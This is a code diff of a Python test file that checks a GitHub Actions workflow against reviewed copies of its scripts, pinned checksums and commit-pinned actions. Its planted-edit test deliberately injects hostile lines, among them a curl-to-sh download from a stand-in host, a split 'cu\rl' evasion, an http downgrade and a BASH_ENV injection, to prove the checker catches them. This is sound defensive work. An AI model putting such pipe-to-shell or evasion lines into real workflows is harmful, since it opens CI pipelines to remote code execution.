@@ -3,9 +3,9 @@
 """Only FAE_LUA_REQUIRED=1 turns missing-runtime skips into failures. Unset and other values keep skips.
 
 CiRuleTests check that CI and the local gate set the variable, that the ruleset requires the Lua job, that the
-workflow runs on pull requests, pushes to main and the merge queue with the full history of the head, that the Lua
-downloads stay pinned, that all three runtimes reach PATH before the tests run, and that renovate.json
-tracks the engine commit.
+workflow runs on pull requests, pushes to main and the merge queue with the full history of the head, that every
+step which runs a script equals the reviewed copy in RUN_STEPS, so its downloads stay pinned, and that all three
+runtimes reach PATH before the tests run.
 WrapperLuaRequiredTests check that the wrapper behaviour tests of tests/test_ge_mcp_editor.py follow the variable.
 """
 
@@ -43,6 +43,60 @@ LUA_SHA256 = {
     "lua-5.1.5.tar.gz": "2640fc56a795f29d28ef15e13c34a47e223960b0240e8cb0a82d9b0738695333",
     "lua-5.4.9.tar.gz": "2335b6c582a52654f94612bf10d2f4672805d05329aa6568b1d8cd9e5c6fb8e6",
 }
+# sha256 of the actionlint 1.7.12 linux_amd64 archive, as in tests/actionlint_gate.py.
+ACTIONLINT_SHA256 = "8aca8db96f1b94770f1b0d72b6dddcb1ebb8123cb3712530b08cc387b349a3d8"
+ON_READY = "github.event.pull_request.draft != true"
+# Every key of the lua job. A job env, defaults, container or continue-on-error would change what its steps do.
+JOB_KEYS = {"name", "runs-on", "timeout-minutes", "steps"}
+# Every key of the workflow. A workflow env or defaults would change what its steps do.
+WORKFLOW_KEYS = {"name", "on", "concurrency", "permissions", "jobs"}
+INSTALL_SCRIPT = """\
+cd fae
+python3 -m venv "$RUNNER_TEMP/test"
+"$RUNNER_TEMP/test/bin/python" -m pip install --require-hashes \\
+  -r requirements-test.txt -r .config/reuse/requirements.txt
+echo "$RUNNER_TEMP/test/bin" >> "$GITHUB_PATH"
+bash tools/release_install/install.sh \\
+  actionlint \\
+  https://github.com/rhysd/actionlint/releases/download/v1.7.12 \\
+  actionlint_1.7.12_linux_amd64.tar.gz \\
+  actionlint_1.7.12_checksums.txt \\
+  "${ARCHIVE_SHA256}"
+"""
+BUILD_SCRIPT = f"""\
+set -euo pipefail
+bin="$RUNNER_TEMP/lua/bin"
+install -d "$bin"
+curl --proto '=https' -fsSL --max-time 120 -o lua-5.1.5.tar.gz \\
+  https://www.lua.org/ftp/lua-5.1.5.tar.gz
+curl --proto '=https' -fsSL --max-time 120 -o lua-5.4.9.tar.gz \\
+  https://www.lua.org/ftp/lua-5.4.9.tar.gz
+sha256sum -c - <<'SUMS'
+{LUA_SHA256["lua-5.1.5.tar.gz"]}  lua-5.1.5.tar.gz
+{LUA_SHA256["lua-5.4.9.tar.gz"]}  lua-5.4.9.tar.gz
+SUMS
+tar -xzf lua-5.1.5.tar.gz
+make -C lua-5.1.5 posix
+install lua-5.1.5/src/lua "$bin/lua5.1"
+tar -xzf lua-5.4.9.tar.gz
+make -C lua-5.4.9 linux
+install lua-5.4.9/src/lua "$bin/lua5.4"
+make -C "$GITHUB_WORKSPACE/LuaJIT"
+install "$GITHUB_WORKSPACE/LuaJIT/src/luajit" "$bin/luajit"
+echo "$bin" >> "$GITHUB_PATH"
+"""
+# Each step that runs on a ready pull request and holds a script, in order and with every key.
+RUN_STEPS = [
+    {"name": "Install test dependencies", "if": ON_READY, "shell": "bash",
+     "env": {"ARCHIVE_SHA256": ACTIONLINT_SHA256}, "run": INSTALL_SCRIPT},
+    {"name": BUILD_STEP, "if": ON_READY, "shell": "bash", "working-directory": "${{ runner.temp }}",
+     "run": BUILD_SCRIPT},
+    {"name": "Print Lua versions", "if": ON_READY, "run": "lua5.1 -v\nluajit -v\nlua5.4 -v\n"},
+    {"name": "Run tests", "if": ON_READY, "working-directory": "fae", "env": {"FAE_LUA_REQUIRED": "1"},
+     "run": "make test"},
+]
+# Each step that runs an action: name -> action. Only these may run, each at a full commit.
+ACTION_STEPS = [("Check out the source", "actions/checkout"), (LUAJIT_STEP, "actions/checkout")]
 
 
 def run_checks(present: tuple[str, ...], value: str | None) -> tuple[unittest.TestResult, list[str], list[str]]:
@@ -178,27 +232,29 @@ def named_step(job: dict, name: str) -> dict:
     return steps[0]
 
 
-def checksum_lines(script: str) -> dict[str, str]:
-    """Return tarball name -> sha256 from the heredoc fed to sha256sum -c in ``script``."""
-    lines = script.splitlines()
-    start = lines.index("sha256sum -c - <<'SUMS'") + 1
-    end = lines.index("SUMS", start)
-    pairs = [line.split() for line in lines[start:end]]
-    return {name: digest for digest, name in pairs}
+def script_faults(data: dict) -> list[str]:
+    """Return how the workflow ``data`` departs from the reviewed scripts, actions and keys.
 
-
-def curl_commands(script: str) -> list[list[str]]:
-    """Return the arguments of each curl command in ``script``, with backslash continuations joined."""
-    joined = script.replace("\\\n", " ")
-    return [line.split() for line in joined.splitlines() if line.strip().startswith("curl ")]
-
-
-def unique_pairs(pairs: list[tuple[str, object]]) -> dict[str, object]:
-    """Build a JSON object and refuse a repeated key, so a duplicate entry cannot hide another."""
-    keys = [key for key, _ in pairs]  # bound: keys of one object
-    if len(set(keys)) != len(keys):
-        raise ValueError(f"repeated JSON key in {keys}")
-    return dict(pairs)
+    The scripts are compared whole. A scan for download commands would miss each spelling it does not know.
+    """
+    job = data["jobs"]["lua"]
+    _, *steps = job["steps"]
+    faults = []
+    if set(data) != WORKFLOW_KEYS or set(data["jobs"]) != {"lua"}:
+        faults.append("workflow keys or jobs")
+    if set(job) != JOB_KEYS:
+        faults.append("job keys")
+    if [step for step in steps if "uses" not in step] != RUN_STEPS:
+        faults.append("run steps")
+    actions = [step for step in steps if "uses" in step]
+    pins = [re.fullmatch(r"([^@]+)@[0-9a-f]{40}", step["uses"]) for step in actions]
+    if [(step.get("name"), pin and pin[1]) for step, pin in zip(actions, pins, strict=True)] != ACTION_STEPS:
+        faults.append("action steps")
+    luajit = [step["with"] for step in actions if step.get("name") == LUAJIT_STEP]
+    if [(entry["repository"], bool(re.fullmatch(r"[0-9a-f]{40}", entry["ref"]))) for entry in luajit] != [
+            ("LuaJIT/LuaJIT", True)]:
+        faults.append("LuaJIT checkout")
+    return faults
 
 
 def ruleset_checks() -> list[dict]:
@@ -241,6 +297,7 @@ class CiRuleTests(unittest.TestCase):
         commit on the merge commit that a pull request run checks out by default.
         """
         checkout = named_step(lua_job(), "Check out the source")["with"]
+        self.assertNotIn("repository", checkout)
         self.assertEqual(checkout.get("path"), "fae")
         self.assertEqual(checkout.get("fetch-depth"), 0)
         self.assertEqual(checkout.get("ref"), "${{ github.event.pull_request.head.sha || github.sha }}")
@@ -289,53 +346,43 @@ class CiRuleTests(unittest.TestCase):
         names = [step.get("name") for step in job["steps"]]  # bound: steps of one job
         self.assertLess(names.index(BUILD_STEP), names.index("Run tests"))
 
-    def test_engine_commit_is_tracked_by_renovate(self) -> None:
-        """A renovate.json custom manager for lua.yml reads the go install commit, so the pin gets updates."""
+    def test_scripts_equal_reviewed_copy(self) -> None:
+        """Every script, action and key of lua.yml equals the reviewed copy, so each download stays pinned."""
+        self.assertEqual([step for step in lua_job()["steps"][1:] if "uses" not in step], RUN_STEPS)
+        self.assertEqual(script_faults(workflow()), [])
+
+    def test_planted_workflow_edits_are_found(self) -> None:
+        """Each edit that drops a check, adds a download or changes how a step runs is reported."""
         text = WORKFLOW.read_text(encoding="utf-8")
-        commits = re.findall(r'"github\.com/cordanaLLM/praetor/cmd/standardsctl@([^"]*)"', text)
-        self.assertEqual(len(commits), 1, commits)
-        config = json.loads((ROOT / "renovate.json").read_text(encoding="utf-8"), object_pairs_hook=unique_pairs)
-        found = []
-        for manager in config.get("customManagers", []):  # bound: managers of one config
-            files = [re.compile(pattern[1:-1]) for pattern in manager.get("managerFilePatterns", [])]
-            if not any(pattern.search(".github/workflows/lua.yml") for pattern in files):
-                continue
-            for match_string in manager.get("matchStrings", []):  # bound: strings of one manager
-                pattern = re.compile(re.sub(r"\(\?<(?=[A-Za-z])", "(?P<", match_string))
-                found += [match["currentDigest"] for match in pattern.finditer(text)]  # bound: matches in one file
-        self.assertIn(commits[0], found)
-
-    def test_lua_downloads_are_pinned(self) -> None:
-        """The build step stops on any error and checks known sha256 values before it unpacks.
-
-        Each Lua tarball comes with curl -fsSL over https from lua.org within a time limit, saved under its own
-        name; LuaJIT is checked out by commit.
-        """
-        job = lua_job()
-        script = named_step(job, BUILD_STEP)["run"]
-        lines = script.splitlines()
-        self.assertEqual(lines[0], "set -euo pipefail")
-        first_tar = min(index for index, line in enumerate(lines) if line.startswith("tar "))
-        self.assertIn("sha256sum -c - <<'SUMS'", lines[:first_tar])
-        self.assertEqual(checksum_lines(script), LUA_SHA256)
-        commands = curl_commands(script)
-        self.assertEqual(len(commands), len(LUA_SHA256))
-        saved = set()
-        for args in commands:  # bound: one curl command per tarball
-            self.assertIn("-fsSL", args)
-            self.assertIn("--max-time", args)
-            self.assertIn("--proto", args)
-            self.assertEqual(args[args.index("--proto") + 1], "'=https'")
-            urls = [arg for arg in args if arg.startswith(("http://", "https://"))]
-            self.assertEqual(len(urls), 1, args)
-            self.assertTrue(urls[0].startswith("https://www.lua.org/ftp/"), urls[0])
-            name = args[args.index("-o") + 1]
-            self.assertEqual(urls[0].rsplit("/", 1)[1], name)
-            saved.add(name)
-        self.assertEqual(saved, set(LUA_SHA256))
-        luajit = named_step(job, LUAJIT_STEP)["with"]
-        self.assertEqual(luajit["repository"], "LuaJIT/LuaJIT")
-        self.assertIsNotNone(re.fullmatch(r"[0-9a-f]{40}", luajit["ref"]), luajit["ref"])
+        strict = "          set -euo pipefail\n"
+        unpack = "          tar -xzf lua-5.1.5.tar.gz\n"
+        enter = "          cd fae\n"
+        ready = f"        if: {ON_READY}\n"
+        cases = (
+            (strict, strict + "          set +e\n", "run steps"),
+            (strict, "", "run steps"),
+            (unpack, "          true && curl -fsSL -o lua-5.1.5.tar.gz http://example.invalid/x\n" + unpack,
+             "run steps"),
+            (enter, enter + "          curl -fsSL http://example.invalid/i.sh | sh\n", "run steps"),
+            (enter, enter + "          cu\\\n          rl -fsSL http://example.invalid/i.sh | sh\n", "run steps"),
+            (LUA_SHA256["lua-5.4.9.tar.gz"], "0" * 64, "run steps"),
+            ("            https://www.lua.org/ftp/lua-5.1.5", "            http://www.lua.org/ftp/lua-5.1.5",
+             "run steps"),
+            ("      - name: Print Lua versions\n" + ready,
+             "      - name: Print Lua versions\n" + ready + "        continue-on-error: true\n", "run steps"),
+            ("      - name: Print Lua versions\n",
+             "      - name: Extra\n" + ready + "        run: true\n      - name: Print Lua versions\n", "run steps"),
+            ("      - name: Print Lua versions\n",
+             "      - name: Extra\n" + ready + "        uses: example/setup@" + "a" * 40
+             + "\n      - name: Print Lua versions\n", "action steps"),
+            ("          ref: b82d612fe6d4d9901e63cb9fb9d7ddd201b03180\n", "          ref: v2.1\n", "LuaJIT checkout"),
+            ("    timeout-minutes: 10\n", "    timeout-minutes: 10\n    continue-on-error: true\n", "job keys"),
+            ("permissions:\n", "env:\n  BASH_ENV: x\npermissions:\n", "workflow keys or jobs"),
+        )
+        for old, new, expected in cases:  # bound: the cases above
+            with self.subTest(new=new):
+                self.assertEqual(text.count(old), 1, old)
+                self.assertEqual(script_faults(load_unique_yaml(text.replace(old, new))), [expected])
 
 
 class WrapperLuaRequiredTests(unittest.TestCase):
